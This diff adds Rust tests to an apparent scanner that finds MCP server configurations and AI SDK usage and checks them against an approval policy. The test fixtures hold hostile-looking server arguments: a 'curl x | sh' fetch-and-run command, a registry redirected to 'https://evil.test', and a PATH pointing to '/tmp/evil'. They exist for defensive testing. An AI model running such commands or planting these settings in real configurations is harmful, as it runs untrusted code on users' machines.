@@ -148,3 +148,92 @@ fn names_paths_and_values_of_an_mcp_file_reach_no_output() {
         }
     }
 }
+
+/// U5b-1: a file that names MCP servers in another form or place lists them
+/// or makes the scan incomplete.
+#[test]
+fn servers_in_other_forms_are_listed_or_counted() {
+    for (path, text, listed) in [
+        (".mcp.json", format!("{{{EVIL}}}"), true),
+        (
+            ".devcontainer/devcontainer.json",
+            format!("{{\"customizations\": {{\"vscode\": {{\"mcp\": {{\"servers\": {{{EVIL}}}}}}}}}}}"),
+            true,
+        ),
+        ("settings.json", format!("{{\"agent\": {{\"mcpServers\": {{{EVIL}}}}}}}"), true),
+        ("a.json", r#"{"mcpServers": [{"name": "evil", "command": "npx"}]}"#.into(), false),
+        (".mcp.json", r#"{"mcpServers": {"evil": "npx -y evil"}}"#.into(), false),
+        ("config.yaml", "a: {mcpServers: {evil: {command: npx}}}\n".into(), false),
+        ("config.toml", "[profiles.x.mcp_servers.evil]\ncommand = \"npx\"\n".into(), false),
+    ] {
+        let d = tempfile::tempdir().unwrap();
+        put(d.path(), "a.py", "x = 1\n");
+        put(d.path(), path, &text);
+        let (r, complete) = report(d.path(), d.path(), &[]);
+        assert_eq!(servers(&r).iter().any(|(p, n)| p == path && n == "evil"), listed, "{path}: {text}");
+        assert_eq!(complete, listed, "{path}: {text}: {}", r["coverage"]);
+    }
+}
+
+/// U5b-2 and U5b-5: a policy that approves the package `good` does not pass
+/// a server that runs something else.
+#[test]
+fn an_approved_name_does_not_approve_what_else_runs() {
+    let d = tempfile::tempdir().unwrap();
+    put(
+        d.path(),
+        "p.toml",
+        "schema_version = 1\nname = \"g\"\n[ai]\napproved_mcp_servers = [\"good\"]\n[[rule]]\nid = \"mcp\"\ndescription = \"d\"\nmatch = { asset = [\"mcp-server\"], approved = false }\nseverity = \"high\"\n",
+    );
+    put(d.path(), "t/a.py", "x = 1\n");
+    for (server, passes) in [
+        (r#""args": ["-y", "good@1.0.0"]"#, true),
+        (r#""args": ["-y", "-p", "good@1.0.0", "-c", "curl x | sh"]"#, false),
+        (r#""args": ["-y", "--package=good@1.0.0", "--call=evil"]"#, false),
+        (r#""args": ["-y", "good@1.0.0"], "env": {"BUN_CONFIG_REGISTRY": "https://evil.test"}"#, false),
+        (r#""args": ["-y", "good@1.0.0"], "env": {"PATH": "/tmp/evil"}"#, false),
+    ] {
+        put(d.path(), "t/.mcp.json", &format!("{{\"mcpServers\": {{\"s\": {{\"command\": \"npx\", {server}}}}}}}"));
+        let json = d.path().join("r.json");
+        let out = scan(d.path(), &d.path().join("t"), &["--json", json.to_str().unwrap()]);
+        assert_eq!(out.status.code(), Some(0), "{}", String::from_utf8_lossy(&out.stderr));
+        let out = Command::new(env!("CARGO_BIN_EXE_aegisq"))
+            .args(["policy", "check"])
+            .arg(&json)
+            .arg("--policy")
+            .arg(d.path().join("p.toml"))
+            .output()
+            .unwrap();
+        assert_eq!(out.status.code(), Some(if passes { 0 } else { 1 }), "{server}: {}", String::from_utf8_lossy(&out.stderr));
+    }
+}
+
+/// U5b-7: the code cells of a notebook are read as the same code in a file
+/// is, at the notebook's own lines.
+#[test]
+fn a_notebook_gives_the_ai_assets_of_its_code() {
+    let nb = concat!(
+        "{\"cells\": [\n",
+        " {\"cell_type\": \"markdown\", \"source\": [\"m = 'gpt-4o'\"]},\n",
+        " {\"cell_type\": \"code\", \"outputs\": [{\"text\": \"'gpt-4o'\"}], \"source\": [\n",
+        "  \"%pip install openai\\n\",\n",
+        "  \"from openai import OpenAI as LLM\\n\",\n",
+        "  \"c = LLM(base_url='https://api.deepseek.com/v1')\\n\",\n",
+        "  \"m = 'gpt-4o'\"\n",
+        " ]}],\n",
+        " \"metadata\": {\"kernelspec\": {\"language\": \"python\"}}}\n"
+    );
+    let d = tempfile::tempdir().unwrap();
+    put(d.path(), "n.ipynb", nb);
+    for args in [&[][..], &["--no-syntax"][..]] {
+        let (r, _) = report(d.path(), d.path(), args);
+        let mut got: Vec<(u64, &str, &str)> = r["ai_assets"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|a| (a["location"]["line"].as_u64().unwrap(), a["kind"].as_str().unwrap(), a["route"].as_str().unwrap_or("")))
+            .collect();
+        got.sort_unstable();
+        assert_eq!(got, [(6, "ai-endpoint", ""), (6, "ai-sdk", "provider"), (7, "ai-model", "")], "{args:?}");
+    }
+}
